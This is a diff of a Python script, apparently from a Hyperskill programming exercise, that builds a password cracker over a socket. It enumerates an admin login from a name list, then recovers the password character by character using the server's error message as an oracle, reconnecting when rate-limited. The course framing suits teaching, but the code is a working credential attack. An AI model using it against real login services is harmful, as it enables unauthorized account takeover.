@@ -13,7 +13,7 @@
 #   2. Tries different passwords until it finds the correct one.
 #   3. Prints the password it found.
 
-# Stage 3
+# Stage 3:
 # In this stage, you should write a program that:
 #   1. Parses the command line and gets two arguments that are IP address and port.
 #   2. Finds the correct password using the list of typical passwords.
@@ -38,9 +38,11 @@ import string
 import sys
 
 BUFFER_SIZE = 1024
+MAX_PASSWORD_LENGTH = 10
 NAMES_FILE = '../data/hyperskill_admin_names.txt'
 LOG_FILE = './log.txt'
 SYMBOL_SET = string.ascii_letters + string.digits
+DUMMY_PASSWORD = 'foo'
 
 def reconnect(hostname, port, old_socket=None):
     if old_socket:
@@ -65,78 +67,82 @@ hostname = sys.argv[1]
 port = int(sys.argv[2])
 user_found = False
 user_name = ''
-password_found = False
-too_many_attempts = False
-need_to_connect = True
-server_socket = None
-successful_password = None
-dummy_password = 'foo'
-password_length = 0
-request = { 'password': dummy_password }
+request = { 'password': DUMMY_PASSWORD }
+
+server_socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+server_socket.connect((hostname, port))
 
 # First, get the admin name
 
 with open(NAMES_FILE, 'r') as f:
     while not user_found:
-        if need_to_connect:
-            server_socket = reconnect(hostname, port, server_socket)
-            need_to_connect = False
-
         user_name = f.readline(BUFFER_SIZE).strip()
         # Build JSON login request
         request['login'] = user_name
         logger.debug(request)
         # Guts of loop stay the same
-        server_socket.send(json.dumps(request).encode())
-        response = json.loads(server_socket.recv(BUFFER_SIZE).decode())
-        logger.debug(response)
-        if response['result'] == 'Wrong password!':
-            user_found = True
-        elif response['result'] == 'Too many attempts to connect!':
-            too_many_attempts = True
-            need_to_connect = True
-        if user_found or too_many_attempts:
+        tried_this_one = False
+        while not tried_this_one:
+            server_socket.send(json.dumps(request).encode())
+            response = json.loads(server_socket.recv(BUFFER_SIZE).decode())
+            logger.debug(response)
+            if response['result'] == 'Wrong password!':
+                user_found = True
+                tried_this_one = True
+            elif response['result'] == 'Too many attempts to connect!':
+                server_socket = reconnect(hostname, port, server_socket)
+                logger.debug('Reconnecting')
+            else:
+                tried_this_one = True
+
+        if user_found:
             break
 
-# Then reuse the password builder from stage 2
-#
-#
-# Dictionary-based brute force generator
-#with open(DICTIONARY_FILE, 'r') as f:
-#    while not password_found:
-#        if need_to_connect:
-#            server_socket = reconnect(hostname, port, server_socket)
-#            need_to_connect = False
-#
-#        while not password_found:
-#            candidate = f.readline(BUFFER_SIZE).strip()
-#            character_list = []
-#            for c in candidate:
-##                if c.isalpha():
-#                    character_list.append([c.upper(), c.lower()])
-#                else:
-#                    character_list.append([c])
-#            for password_chars in itertools.product(*character_list):
-#                password = ''.join(password_chars)
-#
-#                # Guts of loop stay the same
-#                server_socket.send(password.encode())
-#                response = server_socket.recv(BUFFER_SIZE).decode()
-#                if response == 'Connection success!':
-#                    password_found = True
-#                    successful_password = password
-#                elif response == 'Too many attempts':
-#                    too_many_attempts = True
-#                    need_to_connect = True
-#                if password_found or too_many_attempts:
-#                    break
-#
-#        if password_found or too_many_attempts:
-#            break
-#
-#    if password_found:
-#        print(successful_password)
-#
-#    if server_socket is not None:
-#        server_socket.close()
-##
+if not user_found:
+    print('No admin user found')
+else:
+    # Then reuse the password builder from stage 2
+    password_found = False
+    successful_password = None
+    partial_password = ''
+    password_length = 0
+    while password_length <= MAX_PASSWORD_LENGTH and not password_found:
+        password_length += 1
+        have_next_partial = False
+        while not password_found and not have_next_partial:
+            for password_char in SYMBOL_SET:
+                password = partial_password + password_char
+                request['password'] = password
+                logger.debug(request)
+                while True:
+                    server_socket.send(json.dumps(request).encode())
+                    response = json.loads(server_socket.recv(BUFFER_SIZE).decode())
+                    logger.debug(response)
+                    if response['result'] == 'Connection success!':
+                        password_found = True
+                        have_next_partial = True
+                        successful_password = password
+                        break
+                    elif response['result'] == 'Too many attempts to connect!':
+                        server_socket = reconnect(hostname, port, server_socket)
+                        logger.debug('Reconnecting')
+                        continue
+                    elif response['result'] == 'Exception happened during login':
+                        partial_password = password
+                        have_next_partial = True
+                        break
+                    elif response['result'] == 'Wrong password!':
+                        break
+                    elif response['result'] == 'Bad request!':
+                        raise Exception('Bad request!')
+                    else:
+                        raise Exception(f'Unknown response "{response['result']}"')
+
+                if password_found or have_next_partial:
+                    break
+
+    if password_found:
+        json_request = json.dumps(request)
+        print(json_request)
+    else:
+        print('Maximum brute force length exceeded')
